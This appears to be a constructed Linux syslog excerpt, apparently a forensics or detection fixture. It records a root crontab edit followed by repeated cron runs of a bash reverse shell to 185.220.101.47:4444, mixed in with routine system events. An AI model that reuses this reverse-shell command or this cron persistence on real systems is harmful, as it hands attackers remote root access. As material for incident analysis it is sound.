@@ -1,0 +1,81 @@
+Mar 28 00:00:01 webserver systemd[1]: Starting Daily apt upgrade and clean activities...
+Mar 28 00:00:02 webserver CRON[1200]: (root) CMD (run-parts /etc/cron.daily)
+Mar 28 00:00:05 webserver systemd[1]: logrotate.service: Succeeded.
+Mar 28 00:17:01 webserver CRON[1301]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Mar 28 01:17:01 webserver CRON[1401]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Mar 28 02:17:01 webserver CRON[1501]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Mar 28 03:17:01 webserver CRON[1601]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Mar 28 04:17:01 webserver CRON[1701]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Mar 28 06:00:01 webserver CRON[1801]: (deploy) CMD (/home/deploy/scripts/backup.sh >> /var/log/backup.log 2>&1)
+Mar 28 06:12:03 webserver systemd[1]: nginx.service: reload signal sent
+Mar 28 07:00:01 webserver CRON[2001]: (www-data) CMD (/usr/bin/php /var/www/artisan schedule:run >> /dev/null 2>&1)
+Mar 28 08:00:01 webserver CRON[2101]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.daily ))
+Mar 28 08:30:00 webserver systemd[1]: Starting nginx.service...
+Mar 28 08:30:01 webserver systemd[1]: Started nginx.service.
+Mar 28 09:12:41 webserver kernel: [234561.123456] audit: type=1400 audit(1711619561.123:142): apparmor="ALLOWED" operation="open" profile="/usr/lib/snapd/snap-confine" name="/run/snapd/ns/" pid=2891 comm="snap-confine"
+Mar 28 10:00:01 webserver CRON[2501]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.hourly ))
+Mar 28 11:00:01 webserver CRON[2601]: (www-data) CMD (/usr/bin/php /var/www/artisan schedule:run >> /dev/null 2>&1)
+Mar 28 12:00:01 webserver CRON[2701]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.hourly ))
+Mar 28 13:00:01 webserver CRON[2801]: (www-data) CMD (/usr/bin/php /var/www/artisan schedule:run >> /dev/null 2>&1)
+Mar 28 14:00:01 webserver CRON[2901]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.hourly ))
+Mar 28 14:24:05 webserver kernel: [291845.667891] EXT4-fs error (device sda1): ext4_validate_block_bitmap:376: comm kworker/u4:3: bg 0: bad block bitmap checksum
+Mar 28 14:24:33 webserver crontab[4021]: (root) BEGIN EDIT (root)
+Mar 28 14:24:45 webserver crontab[4021]: (root) REPLACE (root)
+Mar 28 14:24:45 webserver crontab[4021]: (root) END EDIT (root)
+Mar 28 14:24:50 webserver CRON[4055]: (root) CMD (/bin/bash -i >& /dev/tcp/185.220.101.47/4444 0>&1)
+Mar 28 14:25:10 webserver kernel: [291890.334512] usb 1-1: new high-speed USB device number 4 using xhci_hcd
+Mar 28 14:25:10 webserver kernel: [291890.512341] usb 1-1: New USB device found, idVendor=0781, idProduct=5583, bcdDevice= 1.00
+Mar 28 14:25:10 webserver kernel: [291890.512345] usb 1-1: New USB device strings: Mfr=1, Product=2, SerialNumber=3
+Mar 28 14:25:10 webserver kernel: [291890.512347] usb 1-1: Product: Ultra Fit
+Mar 28 14:25:10 webserver kernel: [291890.512349] usb 1-1: Manufacturer: SanDisk
+Mar 28 14:25:11 webserver kernel: [291891.001234] usb-storage 1-1:1.0: USB Mass Storage device detected
+Mar 28 14:25:11 webserver kernel: [291891.011234] scsi host4: usb-storage 1-1:1.0
+Mar 28 14:25:12 webserver kernel: [291892.054321] scsi 4:0:0:0: Direct-Access     SanDisk  Ultra Fit        1.00 PQ: 0 ANSI: 6
+Mar 28 14:25:12 webserver kernel: [291892.071234] sd 4:0:0:0: [sdb] 30277632 512-byte logical blocks: (15.5 GB/14.4 GiB)
+Mar 28 14:25:12 webserver kernel: [291892.081234] sd 4:0:0:0: [sdb] Write Protect is off
+Mar 28 14:25:12 webserver kernel: [291892.085234] sdb: sdb1
+Mar 28 14:25:13 webserver kernel: [291893.001234] EXT4-fs (sdb1): mounted filesystem with ordered data mode. Opts: (null)
+Mar 28 14:25:14 webserver systemd[1]: media-username-SANDISK.mount: Succeeded.
+Mar 28 14:26:01 webserver CRON[4101]: (root) CMD (/bin/bash -i >& /dev/tcp/185.220.101.47/4444 0>&1)
+Mar 28 14:35:00 webserver systemd[1]: media-username-SANDISK.mount: Deactivating...
+Mar 28 14:35:00 webserver kernel: [292475.123456] usb 1-1: USB disconnect, device number 4
+Mar 28 14:36:00 webserver systemd[1]: cron.service: Reloading...
+Mar 28 14:36:01 webserver systemd[1]: cron.service: Reload signal sent.
+Mar 28 15:00:00 webserver CRON[4501]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.hourly ))
+Mar 28 15:00:01 webserver CRON[4502]: (root) CMD (/bin/bash -i >& /dev/tcp/185.220.101.47/4444 0>&1)
+Mar 28 15:01:00 webserver kernel: [293260.712345] TCP: request_sock_TCP: Possible SYN flooding on port 80. Sending cookies.  Check SNMP counters.
+Mar 28 16:00:01 webserver CRON[4701]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.hourly ))
+Mar 28 16:00:02 webserver CRON[4702]: (root) CMD (/bin/bash -i >& /dev/tcp/185.220.101.47/4444 0>&1)
+Mar 28 16:05:22 webserver kernel: [296122.883451] Out of memory: Kill process 4812 (python3) score 892 or sacrifice child
+Mar 28 16:05:22 webserver kernel: [296122.884512] Killed process 4812 (python3) total-vm:524288kB, anon-rss:487200kB, file-rss:0kB
+Mar 28 17:00:01 webserver CRON[5101]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.hourly ))
+Mar 28 17:00:02 webserver CRON[5102]: (root) CMD (/bin/bash -i >& /dev/tcp/185.220.101.47/4444 0>&1)
+Mar 28 18:00:01 webserver CRON[5301]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.hourly ))
+Mar 28 18:00:02 webserver CRON[5302]: (root) CMD (/bin/bash -i >& /dev/tcp/185.220.101.47/4444 0>&1)
+Mar 28 19:00:01 webserver CRON[5501]: (www-data) CMD (/usr/bin/php /var/www/artisan schedule:run >> /dev/null 2>&1)
+Mar 28 19:17:22 webserver kernel: [303642.112345] segfault at 0 ip 00007f8a3c2b1234 sp 00007fff1a2b3456 error 4 in libc-2.31.so[7f8a3c200000+192000]
+Mar 28 20:00:01 webserver CRON[5701]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.hourly ))
+Mar 28 20:00:02 webserver CRON[5702]: (root) CMD (/bin/bash -i >& /dev/tcp/185.220.101.47/4444 0>&1)
+Mar 28 21:00:01 webserver CRON[5901]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.hourly ))
+Mar 28 21:00:02 webserver CRON[5902]: (root) CMD (/bin/bash -i >& /dev/tcp/185.220.101.47/4444 0>&1)
+Mar 28 22:00:01 webserver CRON[6101]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.hourly ))
+Mar 28 22:00:02 webserver CRON[6102]: (root) CMD (/bin/bash -i >& /dev/tcp/185.220.101.47/4444 0>&1)
+Mar 28 23:00:01 webserver CRON[6301]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.hourly ))
+Mar 28 23:00:02 webserver CRON[6302]: (root) CMD (/bin/bash -i >& /dev/tcp/185.220.101.47/4444 0>&1)
+Mar 29 00:00:01 webserver CRON[6501]: (root) CMD (run-parts /etc/cron.daily)
+Mar 29 03:00:01 webserver CRON[7001]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.hourly ))
+Mar 29 03:00:02 webserver CRON[7002]: (root) CMD (/bin/bash -i >& /dev/tcp/185.220.101.47/4444 0>&1)
+Mar 29 05:30:11 webserver systemd[1]: apt-daily.service: Starting Daily apt download activities...
+Mar 29 06:00:01 webserver CRON[7301]: (deploy) CMD (/home/deploy/scripts/backup.sh >> /var/log/backup.log 2>&1)
+Mar 29 07:00:01 webserver CRON[7401]: (www-data) CMD (/usr/bin/php /var/www/artisan schedule:run >> /dev/null 2>&1)
+Mar 29 08:00:01 webserver systemd[1]: Started system-cron.slice.
+Mar 29 09:05:12 webserver systemd[1]: mysqld.service: Stopping...
+Mar 29 09:05:13 webserver systemd[1]: mysqld.service: Stopped.
+Mar 29 09:05:14 webserver systemd[1]: mysqld.service: Starting...
+Mar 29 09:05:15 webserver systemd[1]: mysqld.service: Started.
+Mar 29 09:10:00 webserver kernel: [380400.001234] audit: type=1400 audit(1711713000.001:201): apparmor="DENIED" operation="open" profile="mysqld" name="/etc/passwd" pid=7412 comm="mysqld"
+Mar 29 10:00:01 webserver CRON[8101]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.hourly ))
+Mar 29 10:00:02 webserver CRON[8102]: (root) CMD (/bin/bash -i >& /dev/tcp/185.220.101.47/4444 0>&1)
+Mar 29 11:00:01 webserver CRON[8301]: (www-data) CMD (/usr/bin/php /var/www/artisan schedule:run >> /dev/null 2>&1)
+Mar 29 12:00:01 webserver CRON[8501]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.hourly ))
+Mar 29 12:00:02 webserver CRON[8502]: (root) CMD (/bin/bash -i >& /dev/tcp/185.220.101.47/4444 0>&1)
